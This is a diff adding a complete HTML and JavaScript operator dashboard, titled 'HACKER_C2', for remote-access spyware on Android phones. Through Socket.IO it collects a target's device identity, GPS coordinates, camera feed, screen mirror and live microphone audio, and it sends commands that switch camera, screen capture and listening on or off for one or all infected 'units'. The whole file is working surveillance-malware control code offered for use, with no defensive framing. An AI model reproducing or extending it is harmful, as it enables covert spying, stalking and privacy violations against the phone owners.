@@ -1,0 +1,693 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HACKER_C2 | MISSION_CONTROL</title>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;700&display=swap" rel="stylesheet">
+    <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+    <style>
+        :root {
+            --bg: #030303;
+            --sidebar-bg: rgba(10, 10, 10, 0.95);
+            --panel-bg: rgba(20, 20, 20, 0.4);
+            --primary: #00ff41;
+            --primary-dim: rgba(0, 255, 65, 0.3);
+            --accent: #ff003c;
+            --accent-dim: rgba(255, 0, 60, 0.2);
+            --border: rgba(0, 255, 65, 0.15);
+            --text: #e0e0e0;
+            --text-dim: rgba(0, 255, 65, 0.5);
+        }
+
+        * { box-sizing: border-box; }
+
+        body {
+            background: var(--bg);
+            color: var(--text);
+            font-family: 'JetBrains Mono', monospace;
+            margin: 0;
+            padding: 0;
+            overflow: hidden;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Scanline Overlay */
+        body::before {
+            content: " ";
+            display: block;
+            position: absolute;
+            top: 0; left: 0; bottom: 0; right: 0;
+            background: linear-gradient(rgba(18,16,16,0) 50%, rgba(0,0,0,0.15) 50%),
+                        linear-gradient(90deg, rgba(255,0,0,0.03), rgba(0,255,0,0.01), rgba(0,0,255,0.03));
+            background-size: 100% 3px, 3px 100%;
+            pointer-events: none;
+            z-index: 1000;
+        }
+
+        header {
+            height: 60px;
+            background: #000;
+            border-bottom: 1px solid var(--primary);
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0 20px;
+            z-index: 500;
+            box-shadow: 0 0 20px rgba(0, 255, 65, 0.1);
+        }
+
+        .header-hud {
+            display: flex;
+            gap: 20px;
+            align-items: center;
+        }
+
+        .coord-hud {
+            border-left: 2px solid var(--accent);
+            padding: 5px 15px;
+            background: rgba(255, 0, 60, 0.05);
+            display: flex;
+            flex-direction: column;
+            gap: 2px;
+        }
+
+        .coord-hud .hud-label {
+            font-size: 0.5rem;
+            color: var(--accent);
+            letter-spacing: 2px;
+            text-transform: uppercase;
+        }
+
+        .coord-hud .hud-val {
+            font-size: 0.75rem;
+            color: #fff;
+            letter-spacing: 1px;
+        }
+
+        .header-title {
+            letter-spacing: 4px;
+            font-weight: 700;
+            font-size: 0.9rem;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .status-pulse {
+            width: 8px; height: 8px;
+            background: var(--primary);
+            border-radius: 50%;
+            box-shadow: 0 0 10px var(--primary);
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.2; transform: scale(1.3); }
+            100% { opacity: 1; transform: scale(1); }
+        }
+
+        /* --- MAIN LAYOUT --- */
+        .dashboard-container {
+            display: flex;
+            flex-grow: 1;
+            overflow: hidden;
+        }
+
+        /* SIDEBAR (30% or 350px) */
+        .sidebar {
+            width: 350px;
+            background: var(--sidebar-bg);
+            border-right: 1px solid var(--border);
+            display: flex;
+            flex-direction: column;
+            padding: 15px;
+            gap: 15px;
+            z-index: 400;
+            overflow-y: auto;
+        }
+
+        /* MAIN CONTENT AREA */
+        .main-stage {
+            flex-grow: 1;
+            display: flex;
+            flex-direction: column;
+            background: radial-gradient(circle at center, #0a0a0a 0%, #030303 100%);
+            padding: 15px;
+            gap: 15px;
+        }
+
+        /* --- COMPONENTS --- */
+        .panel {
+            background: var(--panel-bg);
+            border: 1px solid var(--border);
+            border-radius: 4px;
+            display: flex;
+            flex-direction: column;
+            position: relative;
+            transition: 0.3s;
+            overflow: hidden; /* Prevent panel from growing with content */
+        }
+
+        .panel:hover {
+            border-color: var(--primary-dim);
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.05);
+        }
+
+        .panel-header {
+            font-size: 0.65rem;
+            color: var(--text-dim);
+            padding: 8px 12px;
+            border-bottom: 1px solid var(--border);
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-weight: 700;
+            background: rgba(0, 0, 0, 0.3);
+        }
+
+        .panel-content {
+            padding: 12px;
+            flex-grow: 1;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            min-height: 0;
+        }
+
+        /* --- SIDEBAR SECTIONS --- */
+        .identity-row {
+            margin-bottom: 12px;
+            border-left: 1px solid var(--primary-dim);
+            padding-left: 10px;
+        }
+        .identity-row .label { font-size: 0.6rem; color: var(--text-dim); display: block; }
+        .identity-row .value { font-size: 0.8rem; color: var(--primary); display: block; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
+        .control-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+        }
+
+        .btn {
+            background: rgba(0, 255, 65, 0.05);
+            border: 1px solid var(--border);
+            color: var(--primary);
+            font-family: 'JetBrains Mono';
+            font-size: 0.65rem;
+            padding: 10px;
+            cursor: pointer;
+            text-transform: uppercase;
+            transition: all 0.2s;
+            text-align: center;
+        }
+
+        .btn:hover {
+            background: var(--primary);
+            color: #000;
+            box-shadow: 0 0 10px var(--primary-dim);
+        }
+
+        .btn-accent {
+            border-color: var(--accent);
+            color: var(--accent);
+            background: rgba(255, 0, 60, 0.05);
+        }
+        .btn-accent:hover {
+            background: var(--accent);
+            color: #fff;
+            box-shadow: 0 0 10px var(--accent-dim);
+        }
+
+        /* --- VISUAL STAGE SECTIONS --- */
+        .intercept-row {
+            display: flex;
+            height: 60%;
+            gap: 15px;
+        }
+
+        .feed-panel { flex: 1; min-width: 0; }
+
+        .visual-container {
+            width: 100%;
+            height: 100%;
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            overflow: hidden;
+            border-radius: 4px;
+        }
+
+        .visual-container img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+
+        .feed-overlay {
+            position: absolute;
+            background: rgba(0, 0, 0, 0.6);
+            color: #fff;
+            font-size: 0.5rem;
+            padding: 4px 8px;
+            border: 1px solid var(--border);
+            z-index: 10;
+        }
+
+        .phone-frame {
+            border: 10px solid #1a1a1a;
+            border-radius: 25px;
+            height: 95%;
+            aspect-ratio: 9/19;
+            background: #000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.1);
+        }
+
+        /* LOG TERMINAL (Bottom) */
+        .terminal-panel {
+            height: 40%;
+            min-height: 200px;
+        }
+
+        #logs {
+            font-size: 0.75rem;
+            line-height: 1.5;
+            overflow-y: auto;
+            flex: 1;
+            min-height: 0;
+            scrollbar-width: thin;
+            scrollbar-color: var(--primary-dim) transparent;
+        }
+        #logs::-webkit-scrollbar { width: 4px; }
+        #logs::-webkit-scrollbar-thumb { background: var(--primary-dim); border-radius: 2px; }
+        #logs::-webkit-scrollbar-track { background: transparent; }
+
+        .log-entry { margin-bottom: 4px; color: var(--text); }
+        .log-entry .tag { color: var(--accent); font-weight: bold; margin-right: 10px; }
+        .log-entry .timestamp { color: var(--text-dim); font-size: 0.65rem; margin-right: 10px; }
+
+        /* Fullscreen Overlay */
+        .fs-overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100vw; height: 100vh;
+            background: rgba(0,0,0,0.95);
+            z-index: 2000;
+            padding: 40px;
+            justify-content: center;
+            align-items: center;
+        }
+        .fs-img {
+            max-width: 100%; max-height: 100%;
+            border: 1px solid var(--primary);
+            box-shadow: 0 0 50px rgba(0, 255, 65, 0.1);
+        }
+        .fs-close {
+            position: absolute; top: 20px; right: 20px;
+            z-index: 2001;
+        }
+
+        /* --- STATS GRID --- */
+        .stats-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+            margin-top: 10px;
+        }
+
+        .stat-box {
+            text-align: center;
+            border: 1px solid rgba(0, 255, 65, 0.05);
+            padding: 10px;
+        }
+
+        .stat-label { font-size: 0.5rem; color: var(--text-dim); text-transform: uppercase; }
+        .stat-val { font-size: 1rem; font-weight: bold; color: #fff; margin: 4px 0; }
+
+        .voice-viz {
+            height: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 2px;
+            margin-top: 5px;
+        }
+        .bar { width: 2px; height: 5px; background: var(--primary); transition: 0.1s; }
+
+        .tag-panel {
+            background: var(--accent-dim);
+            color: var(--accent);
+            padding: 10px;
+            font-size: 0.7rem;
+            text-align: center;
+            border: 1px solid var(--accent);
+            margin-top: 5px;
+        }
+    </style>
+</head>
+<body>
+
+    <header>
+        <div class="header-title">
+            <span class="status-pulse"></span>
+            <span>HACKER_C2 // MISSION_CONTROL_v1</span>
+            <div id="status-text" style="font-size: 0.6rem; color: var(--text-dim); margin-left: 10px; border-left: 1px solid var(--border); padding-left: 10px;">SYSTEM_IDLE: AWAITING_INTERCEPT</div>
+        </div>
+        
+        <div class="header-hud">
+            <div class="coord-hud">
+                <span class="hud-label">📡 TARGET_X</span>
+                <span class="hud-val" id="hud-lat">LAT: --.----</span>
+            </div>
+            <div class="coord-hud" style="border-left-color: var(--primary);">
+                <span class="hud-label" style="color: var(--primary);">🌐 TARGET_Y</span>
+                <span class="hud-val" id="hud-lng">LNG: --.----</span>
+            </div>
+        </div>
+    </header>
+
+    <div id="fs-screen" class="fs-overlay">
+        <button class="btn btn-accent fs-close" onclick="toggleFS(false)">[X] CLOSE_INTERCEPT</button>
+        <img id="fs-target" src="" class="fs-img">
+    </div>
+
+    <div class="dashboard-container">
+        <!-- SIDEBAR: Telemetry & Controls -->
+        <div class="sidebar">
+            
+            <!-- IDENTITY -->
+            <div class="panel">
+                <div class="panel-header">DEVICE_IDENTITY <span id="sync-time" style="font-size: 0.5rem; color: var(--accent);">SYNC: NONE</span></div>
+                <div class="panel-content">
+                    <div style="margin-bottom: 12px;">
+                        <div class="stat-label" style="text-align: left; margin-bottom: 5px; color: var(--primary);">SELECT_TARGET_UNIT</div>
+                        <select id="target-selector" onchange="switchTarget()" style="width: 100%; background: #000; color: var(--primary); border: 1px solid var(--border); padding: 5px; font-family: 'JetBrains Mono'; font-size: 0.6rem; outline: none; cursor: pointer;">
+                            <option value="ALL">BROADCAST_ALL_UNITS</option>
+                        </select>
+                    </div>
+                    <div class="identity-row">
+                        <span class="label">MODEL</span>
+                        <span class="value" id="device-model">WAITING...</span>
+                    </div>
+                    <div class="identity-row">
+                        <span class="label">OS_VERSION</span>
+                        <span class="value" id="device-os">WAITING...</span>
+                    </div>
+                    <div class="identity-row">
+                        <span class="label">EXT_ID</span>
+                        <span class="value" id="device-id" style="font-size: 0.5rem;">WAITING...</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- OVERRIDE CONTROLS -->
+            <div class="panel" style="border-color: var(--accent);">
+                <div class="panel-header" style="color: var(--accent);">C2_OVERRIDE_UNIT</div>
+                <div class="panel-content">
+                    <div style="font-size: 0.5rem; color: var(--accent); margin-bottom: 8px;">VISUAL_INTERCEPT</div>
+                    <div class="control-grid">
+                        <button class="btn" onclick="sendCommand('START')">START</button>
+                        <button class="btn btn-accent" onclick="sendCommand('STOP')">STOP</button>
+                    </div>
+                    <button class="btn" style="width: 100%; margin-top: 8px; border-color: #00ffff; color: #00ffff; background:rgba(0,255,255,0.05);" onclick="sendCommand('TOGGLE_LENS')">FLIP_LENS</button>
+
+                    <div style="font-size: 0.5rem; color: var(--accent); margin: 15px 0 8px;">SCREEN_MIRROR</div>
+                    <div class="control-grid">
+                        <button class="btn" style="border-color: #ffff00; color: #ffff00; background:rgba(255,255,0,0.05);" onclick="sendCommand('MIRROR_ON')">SYNC_ON</button>
+                        <button class="btn btn-accent" onclick="sendCommand('MIRROR_OFF')">HALT</button>
+                    </div>
+
+                    <div style="font-size: 0.5rem; color: var(--accent); margin: 15px 0 8px;">PHONIC_SURVEILLANCE</div>
+                    <div class="control-grid">
+                        <button class="btn" style="border-color: #00ffff; color: #00ffff; background:rgba(0,255,255,0.05);" onclick="sendCommand('VOICE_ON')">LISTEN</button>
+                        <button class="btn btn-accent" onclick="sendCommand('VOICE_OFF')">MUTE</button>
+                    </div>
+
+                </div>
+            </div>
+
+            <!-- SYSTEM STATS -->
+            <div class="panel">
+                <div class="panel-header">SYSTEM_UPLINK_STATS</div>
+                <div class="panel-content">
+                    <div class="stats-grid">
+                        <div class="stat-box">
+                            <div class="stat-label">BATTERY</div>
+                            <div class="stat-val" id="batt-val">--%</div>
+                        </div>
+                        <div class="stat-box">
+                            <div class="stat-label">NET</div>
+                            <div class="stat-val" id="net-type" style="font-size: 0.6rem; color: var(--primary);">OFFLINE</div>
+                        </div>
+                    </div>
+                    
+                    <div style="margin-top: 15px;">
+                        <div class="stat-label" style="text-align: center;">VOICE_WAVEFORM</div>
+                        <div class="voice-viz" id="voice-viz">
+                            <div class="bar"></div><div class="bar"></div><div class="bar"></div><div class="bar"></div>
+                            <div class="bar"></div><div class="bar"></div><div class="bar"></div><div class="bar"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tag-panel">
+                [ ACCESS_GRANT: ALL_SECURED ]
+            </div>
+        </div>
+
+        <!-- MAIN STAGE: Visual Intercepts & Logs -->
+        <div class="main-stage">
+            
+            <!-- TOP ROW: Visual Feeds -->
+            <div class="intercept-row">
+                <!-- CAMERA FEED -->
+                <div class="panel feed-panel">
+                    <div class="panel-header">
+                        <span>LIVE_OPTIC_FEED [LENS: <span id="lens-val">BACK</span>]</span>
+                        <button class="btn" style="padding: 2px 8px; font-size: 0.5rem;" onclick="toggleFS(true, 'remote-visual')">⛶ FULL_SCREEN</button>
+                    </div>
+                    <div class="panel-content visual-container">
+                        <div class="feed-overlay" style="top:5px; left:5px;">CHANNEL: VISUAL_01</div>
+                        <img id="remote-visual" style="display: none; filter: sepia(0.3) brightness(1.1) contrast(1.1);">
+                        <div id="visual-placeholder" style="color: var(--text-dim); font-size: 0.6rem;">AWAITING_UPLINK...</div>
+                    </div>
+                </div>
+
+                <!-- SCREEN MIRROR -->
+                <div class="panel feed-panel">
+                    <div class="panel-header">
+                        <span>FULL_SYSTEM_MIRROR</span>
+                        <button class="btn" style="padding: 2px 8px; font-size: 0.5rem;" onclick="toggleFS(true, 'remote-screen')">⛶ FULL_SCREEN</button>
+                    </div>
+                    <div class="panel-content visual-container">
+                        <div class="feed-overlay" style="top:5px; left:5px;">CHANNEL: SCREEN_01</div>
+                        <div id="mirror-status" style="position: absolute; top: 5px; right: 5px; font-size: 0.45rem; color: var(--accent);">STATUS: INACTIVE</div>
+                        
+                        <div class="phone-frame">
+                            <img id="remote-screen" style="display: none;">
+                            <div id="screen-placeholder" style="color: var(--text-dim); font-size: 0.6rem; text-align: center;">
+                                <div style="font-size: 1.5rem; margin-bottom: 10px;">📵</div>
+                                NO_SCREEN_LINK
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- BOTTOM ROW: Log Terminal -->
+            <div class="panel terminal-panel">
+                <div class="panel-header">INTERCEPT_TERMINAL_STREAM [SPEED: HIGH]</div>
+                <div class="panel-content" style="padding: 8px 15px;">
+                    <div id="logs">
+                        <div class="log-entry"><span class="tag">[SYS]</span> Establishing secure socket... Success.</div>
+                        <div class="log-entry"><span class="tag">[SYS]</span> Handshaking with remote client... Awaiting data.</div>
+                    </div>
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+    <script>
+        const socket = io();
+        const logs = document.getElementById('logs');
+        let currentFSId = null;
+        let activeDevices = {}; // Store states for all devices
+        let currentTargetId = 'ALL';
+
+        // Audio Engine
+        let audioCtx = null, gainNode = null, filterNode = null, nextStartTime = 0;
+        const SAMPLE_RATE = 44100;
+
+        function initAudio() {
+            if (audioCtx) return;
+            audioCtx = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: SAMPLE_RATE });
+            gainNode = audioCtx.createGain(); gainNode.gain.value = 2.5;
+            filterNode = audioCtx.createBiquadFilter(); filterNode.type = "highpass"; filterNode.frequency.value = 200;
+            filterNode.connect(gainNode); gainNode.connect(audioCtx.destination);
+            nextStartTime = audioCtx.currentTime;
+            addLog('AUDIO', 'Playback Engine Online.');
+        }
+
+        function toggleFS(show, imgId = null) {
+            const overlay = document.getElementById('fs-screen');
+            const target = document.getElementById('fs-target');
+            if (show) {
+                const src = document.getElementById(imgId).src;
+                if (!src) return;
+                target.src = src;
+                overlay.style.display = 'flex';
+                currentFSId = imgId;
+            } else {
+                overlay.style.display = 'none';
+                currentFSId = null;
+            }
+        }
+
+        function sendCommand(action) {
+            if (action === 'VOICE_ON') initAudio();
+            const target = document.getElementById('target-selector').value;
+            socket.emit('camera_command', { 
+                action: action, 
+                targetId: target,
+                timestamp: new Date().toISOString() 
+            });
+            addLog('C2_CMD', `Command [${action}] dispatched to [${target}].`);
+        }
+
+        function addLog(tag, msg) {
+            const entry = document.createElement('div');
+            entry.className = 'log-entry';
+            const time = new Date().toLocaleTimeString();
+            entry.innerHTML = `<span class="timestamp">[${time}]</span><span class="tag">[${tag}]</span> ${msg}`;
+            logs.appendChild(entry);
+            requestAnimationFrame(() => logs.scrollTo({ top: logs.scrollHeight, behavior: 'smooth' }));
+        }
+
+        function updateUI(devId) {
+            const data = activeDevices[devId];
+            if (!data) return;
+
+            document.getElementById('status-text').innerText = 'UPLINK_ACTIVE: ' + (data.identity.model || 'DEVICE');
+            document.getElementById('sync-time').innerText = 'SYNC: ' + new Date().toLocaleTimeString();
+            document.getElementById('device-model').innerText = `${data.identity.model} (${data.identity.manufacturer})`;
+            document.getElementById('device-os').innerText = `ANDROID ${data.identity.version}`;
+            document.getElementById('device-id').innerText = data.identity.device_id;
+            document.getElementById('hud-lat').innerText = 'LAT: ' + (data.location?.lat.toFixed(5) || '--');
+            document.getElementById('hud-lng').innerText = 'LNG: ' + (data.location?.lng.toFixed(5) || '--');
+            document.getElementById('batt-val').innerText = (data.system?.battery || '--') + '%';
+            document.getElementById('net-type').innerText = data.system?.network || 'UNKNOWN';
+            
+            const lens = (data.system?.active_lens || 'BACK').toUpperCase();
+            document.getElementById('lens-val').innerText = lens;
+        }
+
+        function switchTarget() {
+            currentTargetId = document.getElementById('target-selector').value;
+            addLog('SYS', `Switched monitor focus to: ${currentTargetId}`);
+            if (currentTargetId !== 'ALL') {
+                updateUI(currentTargetId);
+            }
+        }
+
+        socket.on('device_data', (data) => {
+            console.log("DEBUG: DEVICE_DATA_RECEIVED:", data);
+            const devId = data.identity.device_id;
+            
+            // Register new device in dropdown
+            if (!activeDevices[devId]) {
+                const selector = document.getElementById('target-selector');
+                const opt = document.createElement('option');
+                opt.value = devId;
+                opt.text = `UNIT_${devId.substring(0,6)} [${data.identity.model}]`;
+                selector.add(opt);
+                addLog('PYLD_SYS', `New target identified: ${devId}`);
+            }
+            
+            activeDevices[devId] = data;
+
+            if (currentTargetId === 'ALL' || currentTargetId === devId) {
+                updateUI(devId);
+                addLog('TELEMETRY', `Heartbeat from ${data.identity.model} | RSSI: OPTIMAL`);
+            }
+        });
+
+        socket.on('visual_frame', (data) => {
+            if (currentTargetId !== 'ALL' && currentTargetId !== data.device_id) return;
+            
+            const remoteVisual = document.getElementById('remote-visual');
+            const placeholder = document.getElementById('visual-placeholder');
+            if (data.visual) {
+                const src = 'data:image/jpeg;base64,' + data.visual;
+                remoteVisual.src = src;
+                remoteVisual.style.display = 'block';
+                placeholder.style.display = 'none';
+                if (currentFSId === 'remote-visual') document.getElementById('fs-target').src = src;
+                if (data.lens) document.getElementById('lens-val').innerText = data.lens.toUpperCase();
+            }
+        });
+
+        socket.on('screen_frame', (data) => {
+            if (currentTargetId !== 'ALL' && currentTargetId !== data.device_id) return;
+
+            const remoteScreen = document.getElementById('remote-screen');
+            const placeholder = document.getElementById('screen-placeholder');
+            const statusLabel = document.getElementById('mirror-status');
+            if (data.screen) {
+                remoteScreen.src = data.screen;
+                remoteScreen.style.display = 'block';
+                placeholder.style.display = 'none';
+                statusLabel.innerText = 'STATUS: ACTIVE';
+                statusLabel.style.color = '#00ff41';
+                if (currentFSId === 'remote-screen') document.getElementById('fs-target').src = data.screen;
+            }
+        });
+
+        socket.on('voice_chunk', (data) => {
+            if (currentTargetId !== 'ALL' && currentTargetId !== data.device_id) return;
+
+            if (audioCtx) {
+                if (audioCtx.state === 'suspended') audioCtx.resume();
+                try {
+                    const binary = window.atob(data.audio);
+                    const bytes = new Uint8Array(binary.length);
+                    for (let i = 0; i < binary.length; i++) bytes[i] = binary.charCodeAt(i);
+                    const int16 = new Int16Array(bytes.buffer);
+                    const float32 = new Float32Array(int16.length);
+                    for (let i = 0; i < int16.length; i++) float32[i] = int16[i] / 32768.0;
+                    const buf = audioCtx.createBuffer(1, float32.length, SAMPLE_RATE);
+                    buf.getChannelData(0).set(float32);
+                    const src = audioCtx.createBufferSource();
+                    src.buffer = buf; src.connect(filterNode);
+                    if (nextStartTime < audioCtx.currentTime) nextStartTime = audioCtx.currentTime + 0.05;
+                    src.start(nextStartTime);
+                    nextStartTime += buf.duration;
+                } catch (e) {}
+            }
+            const bars = document.querySelectorAll('.bar');
+            bars.forEach(b => {
+                const h = 5 + Math.random() * 25;
+                b.style.height = h + 'px';
+                b.style.background = h > 18 ? 'var(--accent)' : 'var(--primary)';
+            });
+            setTimeout(() => bars.forEach(b => b.style.height = '5px'), 100);
+        });
+
+        socket.on('c2_log', (data) => addLog('DEVICE', data.message));
+        socket.on('connect', () => addLog('SOCKET', 'Local Uplink Established.'));
+    </script>
+</body>
+</html>
